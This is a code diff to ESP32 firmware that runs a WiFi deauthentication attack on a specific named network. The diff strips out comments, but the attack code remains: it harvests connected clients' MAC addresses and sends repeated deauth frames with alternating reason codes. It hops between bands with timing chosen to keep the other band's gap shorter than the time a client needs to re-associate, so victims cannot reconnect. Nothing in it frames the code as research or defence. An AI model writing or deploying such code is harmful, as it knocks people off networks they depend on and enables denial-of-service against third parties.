@@ -3,7 +3,7 @@
 #include <esp_system.h>
 #include <cstring>
 
-#define BUTTON_B_GPIO 28  // XIAO ESP32-C5 'B' (Boot) button, active-low
+#define BUTTON_B_GPIO 28
 
 static const char* TARGET_SSID = "Airtel_hars_3341";
 enum Phase { PHASE_SCAN, PHASE_BURST };
@@ -29,8 +29,6 @@ void check_button_reset() {
   }
 }
 
-// Pull every MAC the harvest mailbox caught during the last rounds.
-// No dedicated sniff windows: discovery runs concurrently with the hammer.
 static void drain_harvested_clients() {
   uint8_t mac[6];
   while (deauth_mod::harvest_pop(mac)) {
@@ -98,17 +96,8 @@ void loop() {
     }
 
     case PHASE_BURST: {
-      // Victim identification runs concurrently with the deauth hammer:
-      // kicked clients probe/auth/assoc, and the rx callback catches those
-      // during our normal band dwells. Drain and promote to unicast targeting.
       drain_harvested_clients();
-
-      // Alternate reason codes: 1 (unspecified) / 2 (previous auth no
-      // longer valid) -- some stacks apply different reconnect backoff.
       uint16_t reason = (burst_rounds & 1) ? 1 : 2;
-      // Dwell per visit: ~20 reps (~25ms) so the radio settles and actually
-      // transmits on the right band, then hop. The other band's clean
-      // window stays far below the ~100-200ms a re-association needs.
       for (size_t i = 0; i < targetIndex; i++) {
         esp_err_t err = deauth_mod::send_deauth_hop(
             targetBSSIDs[i],
